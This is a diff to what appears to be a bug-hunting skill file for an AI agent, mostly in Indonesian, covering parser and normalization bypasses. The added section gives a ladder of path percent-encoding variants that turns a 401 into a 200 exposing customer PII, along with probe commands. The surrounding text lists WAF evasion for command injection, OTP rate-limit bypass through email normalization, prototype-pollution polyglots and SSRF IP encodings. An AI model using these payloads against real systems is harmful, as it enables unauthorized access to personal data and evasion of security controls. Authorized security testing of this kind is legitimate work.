@@ -1,6 +1,6 @@
 ---
 name: hunt-parser-bypass
-description: Parser & normalization differential bypasses — static-extension 401 bypass (?refID=1/.css), Apache /.&./ traversal, command-injection WAF obfuscation (backslash + $IFS + hex + wildcards), email normalization OTP/rate-limit bypass (plus/dots/case/comments), prototype-pollution polyglot, and SSRF hostname-vs-IP (packed encodings, nip.io). Use at the 401/403 gate, when a WAF blocks a payload, when OTP attempts lock, or when filter and backend parse the same input differently.
+description: Parser & normalization differential bypasses — path-segment percent-encoding (/%61pi/ws/kunden), static-extension 401 bypass (?refID=1/.css), Apache /.&./ traversal, command-injection WAF obfuscation (backslash + $IFS + hex + wildcards), email normalization OTP/rate-limit bypass (plus/dots/case/comments), prototype-pollution polyglot, and SSRF hostname-vs-IP (packed encodings, nip.io). Use at the 401/403 gate, when a WAF blocks a payload, when OTP attempts lock, or when filter and backend parse the same input differently.
 ---
 
 # HUNT-PARSER-BYPASS — Parser & Normalization Differentials
@@ -19,7 +19,7 @@ description: Parser & normalization differential bypasses — static-extension 4
 
 | Keluarga | Yang berbeda | Contoh |
 |---|---|---|
-| **Path normalization** | auth filter vs router/static handler | `?refID=1/.css`, `/.&./`, `..;/` |
+| **Path normalization** | auth filter vs router/static handler | `?refID=1/.css`, `/.&./`, `..;/`, `/%61pi/...` |
 | **Token/string normalization** | rate limiter vs account lookup | `victim+1@`, `VICTIM@`, `victim(1)@` |
 | **Serialization/merge** | validator vs deep-merge | `__proto__` + `constructor.prototype` |
 | **Hostname vs IP** | allowlist hostname vs blocklist IP | packed `2130706433` / `017700000001` / `0x7f000001`, `127.0.0.1.nip.io` |
@@ -67,6 +67,74 @@ static asset (public), sementara router/backend tetap memproses
 **Verdict:** `200 + data` yang tidak muncul di baseline = **BYPASSED/HIT**.
 `200` halaman error/login/status-code bug = bukan bypass — catat sebagai
 anomali routing. `401 → 404/405` = peta route, bukan HIT.
+
+---
+
+## 1b. Segment percent-encoding (401 → 200 + PII)
+
+Pola nyata: route **sama** diterima auth filter sebagai satu string, lalu
+di-decode oleh router. Filter membandingkan prefix mentah; router memproses
+path hasil decode. Satu segmen yang di-encode sudah cukup:
+
+```http
+# Control — route ada, protected
+GET /api/ws/kunden HTTP/1.1
+→ 401 Unauthorized
+
+# Bypass — segmen pertama di-encode
+GET /%61pi/ws/kunden HTTP/1.1
+→ 200 OK + JSON kunden (PII)
+```
+
+Ini **bukan** static-extension (§1) dan **bukan** traversal (§2): tidak ada
+suffix/`..`; hanya representasi berbeda dari path yang sama. Filter auth
+memakai string mentah, router memakai hasil `decodeURIComponent`.
+
+### Tangga varian (berurutan; berhenti saat 200+data)
+
+| # | Varian | Contoh |
+|---|---|---|
+| 1 | encode karakter pertama segmen 1 | `/%61pi/ws/kunden` |
+| 2 | encode karakter pertama segmen lain | `/api/%77s/kunden`, `/api/ws/%6Bunden` |
+| 3 | encode seluruh segmen | `/%61%70%69/ws/kunden` |
+| 4 | double-encode | `/%2561pi/ws/kunden` |
+| 5 | case per segmen / all-cap | `/Api/ws/kunden`, `/API/WS/KUNDEN` |
+| 6 | dot/slash encoding | `/%2e/api/ws/kunden`, `/api%2fws%2fkunden` |
+| 7 | overlong UTF-8 slash | `/%C0%AFapi/ws/kunden` |
+| 8 | trailing terminator | `/api/ws/kunden%20`, `;%2F`, `%00`, `/.` |
+
+**Kirim path mentah.** `curl` menormalisasi `..`/`//`; gunakan
+`curl --path-as-is`, `http.client.putrequest`, atau `diff_probe.py`.
+Kalau tool menormalkan, mutasi hilang sebelum sampai server — terlihat
+"tidak ada bypass" padahal belum diuji.
+
+### Oracle & bukti
+
+```bash
+python3 skills/bughunt-core/scripts/mutate_path.py https://api.example.com/api/ws/kunden --limit 60
+python3 skills/bughunt-core/scripts/diff_probe.py https://api.example.com/api/ws/kunden \
+  --from-mutate --max 60 --delay 0.3
+```
+
+Yang dicari **divergence**, bukan "200" saja: status, Content-Type, panjang,
+hash body, dan jumlah indikator PII. `401→404/405` = `MAP` (peta), bukan HIT.
+`200` identik dengan soft-404 baseline = `SOFT-404`, bukan HIT.
+
+### Verdict
+
+- `AUTH-BYPASS?` + data/PII berbeda dari control → **HIT**, replay manual,
+  lalu nilai dampak (read? write? cross-tenant?).
+- `MAP`/404 → route tidak ada; jangan paksa.
+- Semua ditolak → `DEAD (MUT 40/40 seed=<hex>)`; tanpa anotasi itu statusnya
+  tetap OPEN (gate §0I-2).
+- `AUTH-BLOCKED` = residual, bukan "sudah diuji".
+
+### Catatan WebSocket
+
+Route HTTP di bawah prefix WS (`/api/ws/...`) sering **tidak** melewati
+middleware auth yang sama dengan handshake WS. Kalau handshake `wss://`
+terblokir, tetap uji **HTTP sibling** dengan path yang sama (`GET`/`POST`),
+termasuk varian encoding di atas. Skill `hunt-websocket` §HTTP-sibling.
 
 ---
 
